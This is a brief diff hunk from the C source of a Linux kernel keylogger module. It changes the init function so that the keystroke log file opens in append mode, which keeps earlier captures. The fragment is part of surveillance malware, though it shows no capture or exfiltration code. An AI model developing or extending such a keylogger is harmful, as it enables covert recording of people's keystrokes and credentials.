@@ -189,7 +189,7 @@ static int __init k_key_logger_init(void)
     INIT_WORK(&klogger->writer_task, &write_log_task);
     
     // Open the log file
-    if(IS_ERR(klogger->log_file = filp_open(LOG_FILE_PATH, O_CREAT | O_RDWR, 0644)))
+    if(IS_ERR(klogger->log_file = filp_open(LOG_FILE_PATH, O_CREAT | O_RDWR | O_APPEND, 0644)))
     {
         pr_info("Unable to create a log file\n");
     	return -EINVAL;
